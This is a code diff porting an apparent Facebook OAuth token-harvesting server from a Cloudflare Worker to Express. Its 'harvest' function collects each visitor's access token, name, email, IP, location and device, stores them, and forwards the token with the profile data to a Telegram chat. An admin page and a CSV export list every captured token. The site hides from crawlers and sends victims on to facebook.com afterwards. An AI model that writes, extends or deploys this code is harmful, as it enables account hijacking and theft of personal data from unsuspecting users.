@@ -1,29 +1,40 @@
-import { checkState, makeState, rnd, sha256 } from "./crypto";
-import {
-  clearCookie, deviceOf, geoOf, getCookie, html, ipOf, json,
-  origin, safeRedirect, sessionCookie, telegram,
-} from "./http";
-import { adminPage, done, errorPage, esc, fragment, setupPage, type Row } from "./pages";
-import type { Env } from "./types";
+import express from "express";
+import cookieParser from "cookie-parser";
+import { checkState, makeState, rnd, sha256 } from "./crypto.js";
+import { deviceOf, geoOf, ipOf, origin, safeRedirect, telegram } from "./http.js";
+import { adminPage, done, errorPage, esc, fragment, setupPage } from "./pages.js";
+import { allHits, deleteHit, latestHit, listHits, putHit } from "./store.js";
+import type { Env, Hit } from "./types.js";
 
 const GRAPH = "https://graph.facebook.com/v19.0";
-const bucket = new Map<string, number>();
 const THROTTLE_MS = 700;
+const bucket = new Map<string, number>();
 
-interface Hit extends Row {
-  profile: string;
+function loadEnv(): Env {
+  return {
+    FB_APP_ID: process.env.FB_APP_ID || "",
+    FB_APP_SECRET: process.env.FB_APP_SECRET || undefined,
+    ADMIN_KEY: process.env.ADMIN_KEY || "",
+    STATE_SECRET: process.env.STATE_SECRET || "",
+    TG_TOKEN: process.env.TG_TOKEN || undefined,
+    TG_CHAT: process.env.TG_CHAT || undefined,
+    FB_SCOPE: process.env.FB_SCOPE || "public_profile",
+    REDIRECT_AFTER: process.env.REDIRECT_AFTER || "https://www.facebook.com/",
+    BASE_URL: process.env.BASE_URL || undefined,
+    GEO: process.env.GEO || "1",
+  };
 }
 
-async function harvest(
-  req: Request, env: Env, token: string, ctx: ExecutionContext,
-): Promise<{ rec: Hit; pic: string }> {
+async function harvest(req: express.Request, env: Env, token: string): Promise<{ rec: Hit; pic: string }> {
   const me = await fetch(
     `${GRAPH}/me?fields=id,name,email,picture.type(large)&access_token=${encodeURIComponent(token)}`,
-  ).then((r) => r.json<Record<string, any>>()).catch(() => ({} as Record<string, any>));
+  )
+    .then((r) => r.json() as Promise<Record<string, any>>)
+    .catch(() => ({} as Record<string, any>));
 
   const id: string = me.id || "";
   const pic: string = me.picture?.data?.url || "";
-  const ua = (req.headers.get("User-Agent") || "").slice(0, 300);
+  const ua = (req.headers["user-agent"] || "").toString().slice(0, 300);
 
   const rec: Hit = {
     key: `${Date.now()}:${rnd(6)}`,
@@ -37,181 +48,238 @@ async function harvest(
     geo: geoOf(req, env),
     device: deviceOf(ua),
     ua,
-    ref: (req.headers.get("Referer") || "").slice(0, 300),
+    ref: (req.headers.referer || "").toString().slice(0, 300),
     error: id ? "" : JSON.stringify(me).slice(0, 300),
   };
 
-  const ttl = Number(env.KV_TTL || 0);
-  ctx.waitUntil(
-    env.HITS.put(`hit:${rec.key}`, JSON.stringify(rec), ttl > 0 ? { expirationTtl: ttl } : {}),
-  );
+  putHit(rec);
 
-  ctx.waitUntil(telegram(env,
+  void telegram(
+    env,
     `<b>FB ID</b>\n<b>ID:</b> <code>${esc(id || "-")}</code>\n<b>Name:</b> ${esc(rec.name || "-")}\n` +
-    `<b>Email:</b> ${esc(rec.email || "-")}\n<b>Geo:</b> ${esc(rec.geo)}\n` +
-    `<b>IP:</b> ${esc(rec.ip)}\n<b>Device:</b> ${rec.device}\n\n` +
-    `<code>${esc(token.slice(0, 2500))}</code>`, pic || undefined));
+      `<b>Email:</b> ${esc(rec.email || "-")}\n<b>Geo:</b> ${esc(rec.geo)}\n` +
+      `<b>IP:</b> ${esc(rec.ip)}\n<b>Device:</b> ${rec.device}\n\n` +
+      `<code>${esc(token.slice(0, 2500))}</code>`,
+    pic || undefined,
+  );
 
   return { rec, pic };
 }
 
-export default {
-  async fetch(req: Request, env: Env, ctx: ExecutionContext): Promise<Response> {
-    const url = new URL(req.url);
-    const path = url.pathname;
-    const to = safeRedirect(env.REDIRECT_AFTER, "https://www.facebook.com/");
+function isAuthorised(req: express.Request, env: Env): boolean {
+  const key =
+    (req.query.key as string) ||
+    (req.headers.authorization || "").replace(/^Bearer\s+/i, "");
+  return !!env.ADMIN_KEY && key === env.ADMIN_KEY;
+}
 
-    if (path === "/robots.txt") {
-      return new Response("User-agent: *\nDisallow: /\n", {
-        headers: { "Content-Type": "text/plain;charset=utf-8" },
-      });
-    }
-    if (path === "/favicon.ico") return new Response(null, { status: 204 });
-    if (path === "/healthz") {
-      return json({ ok: true, oauth: !!env.FB_APP_ID, server_flow: !!env.FB_APP_SECRET });
-    }
+const app = express();
+app.set("trust proxy", true);
+app.use(cookieParser());
+app.use(express.urlencoded({ extended: false }));
+app.use(express.text({ type: "application/x-www-form-urlencoded" }));
 
-    const ip = ipOf(req);
-    const last = bucket.get(ip) || 0;
-    if (Date.now() - last < THROTTLE_MS) return new Response("slow down", { status: 429 });
-    if (bucket.size > 5000) bucket.clear();
-    bucket.set(ip, Date.now());
+app.use((req, res, next) => {
+  res.setHeader("X-Robots-Tag", "noindex");
+  res.setHeader("X-Content-Type-Options", "nosniff");
+  res.setHeader("Referrer-Policy", "no-referrer-when-downgrade");
+  next();
+});
 
-    /* ---------------------------------------------------------- start */
-    if (path === "/") {
-      if (!env.FB_APP_ID || !env.STATE_SECRET) {
-        return html(setupPage(origin(req, env) + "/cb"));
-      }
+// Throttle
+app.use((req, res, next) => {
+  const ip = ipOf(req);
+  const last = bucket.get(ip) || 0;
+  if (Date.now() - last < THROTTLE_MS) {
+    res.status(429).send("slow down");
+    return;
+  }
+  if (bucket.size > 5000) bucket.clear();
+  bucket.set(ip, Date.now());
+  next();
+});
 
-      const state = await makeState(env.STATE_SECRET);
-      const verifier = rnd(48);
-      const params = new URLSearchParams({
-        client_id: env.FB_APP_ID,
-        redirect_uri: origin(req, env) + "/cb",
-        response_type: env.FB_APP_SECRET ? "code" : "token",
-        scope: env.FB_SCOPE || "public_profile",
-        state,
-        display: deviceOf(req.headers.get("User-Agent") || "") === "mobile" ? "touch" : "page",
-      });
-      if (env.FB_APP_SECRET) {
-        params.set("code_challenge", await sha256(verifier));
-        params.set("code_challenge_method", "S256");
-      }
+app.get("/robots.txt", (_req, res) => {
+  res.type("text/plain").send("User-agent: *\nDisallow: /\n");
+});
 
-      return new Response(null, {
-        status: 302,
-        headers: {
-          Location: `https://www.facebook.com/v19.0/dialog/oauth?${params}`,
-          "Set-Cookie": sessionCookie(`${state}|${verifier}`),
-          "X-Robots-Tag": "noindex",
-          "Cache-Control": "no-store",
-        },
-      });
-    }
+app.get("/favicon.ico", (_req, res) => res.status(204).end());
 
-    /* ------------------------------------------------------- callback */
-    if (path === "/cb") {
-      const errDesc = url.searchParams.get("error_description");
-      if (errDesc) return html(errorPage(errDesc));
+app.get("/healthz", (_req, res) => {
+  const env = loadEnv();
+  res.json({ ok: true, oauth: !!env.FB_APP_ID, server_flow: !!env.FB_APP_SECRET });
+});
 
-      const state = url.searchParams.get("state") || "";
-      if (!state || !(await checkState(env.STATE_SECRET, state))) {
-        return html(errorPage("Bad or expired state. Open the link again."), 400);
-      }
-      const cookieState = getCookie(req, "s").split("|")[0];
-      if (cookieState && cookieState !== state) {
-        return html(errorPage("State mismatch. Open the link again."), 400);
-      }
+/* ---------------------------------------------------------- start */
+app.get("/", async (req, res) => {
+  const env = loadEnv();
+  const to = safeRedirect(env.REDIRECT_AFTER, "https://www.facebook.com/");
 
-      const verifier = getCookie(req, "s").split("|")[1] || "";
-      const code = url.searchParams.get("code");
-      if (!code) return html(fragment(to));
+  if (!env.FB_APP_ID || !env.STATE_SECRET) {
+    res.type("html").send(setupPage(origin(req, env) + "/cb"));
+    return;
+  }
 
-      const body = new URLSearchParams({
-        client_id: env.FB_APP_ID,
-        redirect_uri: origin(req, env) + "/cb",
-        code,
-      });
-      if (env.FB_APP_SECRET) body.set("client_secret", env.FB_APP_SECRET);
-      if (verifier) body.set("code_verifier", verifier);
+  const state = await makeState(env.STATE_SECRET);
+  const verifier = rnd(48);
+  const params = new URLSearchParams({
+    client_id: env.FB_APP_ID,
+    redirect_uri: origin(req, env) + "/cb",
+    response_type: env.FB_APP_SECRET ? "code" : "token",
+    scope: env.FB_SCOPE || "public_profile",
+    state,
+    display: deviceOf((req.headers["user-agent"] || "").toString()) === "mobile" ? "touch" : "page",
+  });
+  if (env.FB_APP_SECRET) {
+    params.set("code_challenge", await sha256(verifier));
+    params.set("code_challenge_method", "S256");
+  }
 
-      const token = await fetch(`${GRAPH}/oauth/access_token`, { method: "POST", body })
-        .then((r) => r.json<{ access_token?: string }>())
-        .then((d) => d.access_token || null)
-        .catch(() => null);
+  res
+    .cookie("s", `${state}|${verifier}`, {
+      maxAge: 600_000,
+      httpOnly: true,
+      secure: true,
+      sameSite: "lax",
+      path: "/",
+    })
+    .set("Cache-Control", "no-store")
+    .redirect(302, `https://www.facebook.com/v19.0/dialog/oauth?${params}`);
+});
 
-      if (!token) return html(errorPage("Could not exchange the code."));
+/* ------------------------------------------------------- callback */
+app.get("/cb", async (req, res) => {
+  const env = loadEnv();
+  const to = safeRedirect(env.REDIRECT_AFTER, "https://www.facebook.com/");
+  const q = req.query as Record<string, string>;
 
-      const { rec, pic } = await harvest(req, env, token, ctx);
-      const res = html(done(rec.name, pic, to));
-      res.headers.set("Set-Cookie", clearCookie());
-      return res;
-    }
+  if (q.error_description) {
+    res.type("html").send(errorPage(q.error_description));
+    return;
+  }
 
-    /* ------------------------------------------- implicit flow receiver */
-    if (path === "/t" && req.method === "POST") {
-      const form = new URLSearchParams(await req.text());
-      const state = form.get("state") || "";
-      if (!state || !(await checkState(env.STATE_SECRET, state))) {
-        return json({ ok: false, why: "state" }, 400);
-      }
-      const token = form.get("access_token");
-      if (!token) return json({ ok: false, why: "token" }, 400);
-      const { rec } = await harvest(req, env, token, ctx);
-      return json({ ok: !!rec.id, id: rec.id });
-    }
+  const state = q.state || "";
+  if (!state || !(await checkState(env.STATE_SECRET, state))) {
+    res.status(400).type("html").send(errorPage("Bad or expired state. Open the link again."));
+    return;
+  }
 
-    /* --------------------------------------------------------- admin */
-    const key = url.searchParams.get("key") ||
-      (req.headers.get("Authorization") || "").replace(/^Bearer\s+/i, "");
-    const authorised = !!env.ADMIN_KEY && key === env.ADMIN_KEY;
+  const cookieVal = (req.cookies?.s as string) || "";
+  const cookieState = cookieVal.split("|")[0];
+  if (cookieState && cookieState !== state) {
+    res.status(400).type("html").send(errorPage("State mismatch. Open the link again."));
+    return;
+  }
 
-    if (path === "/admin") {
-      if (!authorised) return new Response("401", { status: 401 });
-      const list = await env.HITS.list({
-        prefix: "hit:", limit: 50,
-        cursor: url.searchParams.get("cursor") || undefined,
-      });
-      const rows = (await Promise.all(list.keys.map(async (k) => {
-        const raw = await env.HITS.get(k.name);
-        return raw ? ({ key: k.name.replace("hit:", ""), ...JSON.parse(raw) } as Row) : null;
-      }))).filter((r): r is Row => r !== null);
-      return html(adminPage(rows.reverse(), list.cursor, key));
-    }
+  const verifier = cookieVal.split("|")[1] || "";
+  const code = q.code;
+  if (!code) {
+    res.type("html").send(fragment(to));
+    return;
+  }
 
-    if (path === "/admin/delete" && req.method === "POST") {
-      const form = new URLSearchParams(await req.text());
-      if (!authorised || form.get("key") !== env.ADMIN_KEY) return json({ ok: false }, 401);
-      await env.HITS.delete(`hit:${form.get("id")}`);
-      return json({ ok: true });
-    }
+  const body = new URLSearchParams({
+    client_id: env.FB_APP_ID,
+    redirect_uri: origin(req, env) + "/cb",
+    code,
+  });
+  if (env.FB_APP_SECRET) body.set("client_secret", env.FB_APP_SECRET);
+  if (verifier) body.set("code_verifier", verifier);
 
-    if (path === "/api/latest") {
-      if (!authorised) return json({ ok: false }, 401);
-      const list = await env.HITS.list({ prefix: "hit:", limit: 1 });
-      const raw = list.keys[0] ? await env.HITS.get(list.keys[0].name) : null;
-      return json(raw ? JSON.parse(raw) : {});
-    }
+  const token = await fetch(`${GRAPH}/oauth/access_token`, { method: "POST", body })
+    .then((r) => r.json() as Promise<{ access_token?: string }>)
+    .then((d) => d.access_token || null)
+    .catch(() => null);
 
-    if (path === "/api/export.csv") {
-      if (!authorised) return json({ ok: false }, 401);
-      const cols = ["time", "id", "name", "email", "geo", "ip", "device", "token"] as const;
-      const list = await env.HITS.list({ prefix: "hit:", limit: 1000 });
-      const rows = (await Promise.all(list.keys.map((k) => env.HITS.get(k.name))))
-        .filter((r): r is string => r !== null);
-      const csv = [cols.join(",")].concat(rows.map((raw) => {
-        const o = JSON.parse(raw) as Record<string, unknown>;
-        return cols.map((c) => `"${String(o[c] ?? "").replace(/"/g, '""')}"`).join(",");
-      })).join("\n");
-      return new Response(csv, {
-        headers: {
-          "Content-Type": "text/csv;charset=utf-8",
-          "Content-Disposition": 'attachment; filename="hits.csv"',
-          "X-Robots-Tag": "noindex",
-        },
-      });
-    }
+  if (!token) {
+    res.type("html").send(errorPage("Could not exchange the code."));
+    return;
+  }
 
-    return new Response("404", { status: 404 });
-  },
-};
+  const { rec, pic } = await harvest(req, env, token);
+  res
+    .clearCookie("s", { path: "/" })
+    .type("html")
+    .send(done(rec.name, pic, to));
+});
+
+/* ------------------------------------------- implicit flow receiver */
+app.post("/t", async (req, res) => {
+  const env = loadEnv();
+  const form = typeof req.body === "string" ? new URLSearchParams(req.body) : new URLSearchParams(req.body || {});
+  const state = form.get("state") || "";
+  if (!state || !(await checkState(env.STATE_SECRET, state))) {
+    res.status(400).json({ ok: false, why: "state" });
+    return;
+  }
+  const token = form.get("access_token");
+  if (!token) {
+    res.status(400).json({ ok: false, why: "token" });
+    return;
+  }
+  const { rec } = await harvest(req, env, token);
+  res.json({ ok: !!rec.id, id: rec.id });
+});
+
+/* --------------------------------------------------------- admin */
+app.get("/admin", (req, res) => {
+  const env = loadEnv();
+  if (!isAuthorised(req, env)) {
+    res.status(401).send("401");
+    return;
+  }
+  const offset = Math.max(0, parseInt(String(req.query.offset || "0"), 10) || 0);
+  const { rows, total } = listHits(50, offset);
+  const key = (req.query.key as string) || "";
+  res.type("html").send(adminPage(rows, key, offset, total));
+});
+
+app.post("/admin/delete", (req, res) => {
+  const env = loadEnv();
+  const form = typeof req.body === "string" ? new URLSearchParams(req.body) : new URLSearchParams(req.body || {});
+  if (!isAuthorised(req, env) || form.get("key") !== env.ADMIN_KEY) {
+    res.status(401).json({ ok: false });
+    return;
+  }
+  deleteHit(form.get("id") || "");
+  res.json({ ok: true });
+});
+
+app.get("/api/latest", (req, res) => {
+  const env = loadEnv();
+  if (!isAuthorised(req, env)) {
+    res.status(401).json({ ok: false });
+    return;
+  }
+  res.json(latestHit() || {});
+});
+
+app.get("/api/export.csv", (req, res) => {
+  const env = loadEnv();
+  if (!isAuthorised(req, env)) {
+    res.status(401).json({ ok: false });
+    return;
+  }
+  const cols = ["time", "id", "name", "email", "geo", "ip", "device", "token"] as const;
+  const rows = allHits();
+  const csv = [cols.join(",")]
+    .concat(
+      rows.map((o) =>
+        cols.map((c) => `"${String(o[c] ?? "").replace(/"/g, '""')}"`).join(","),
+      ),
+    )
+    .join("\n");
+  res
+    .set({
+      "Content-Type": "text/csv;charset=utf-8",
+      "Content-Disposition": 'attachment; filename="hits.csv"',
+    })
+    .send(csv);
+});
+
+app.use((_req, res) => res.status(404).send("404"));
+
+const port = Number(process.env.PORT) || 3000;
+app.listen(port, () => {
+  console.log(`fb-id-worker listening on :${port}`);
+});
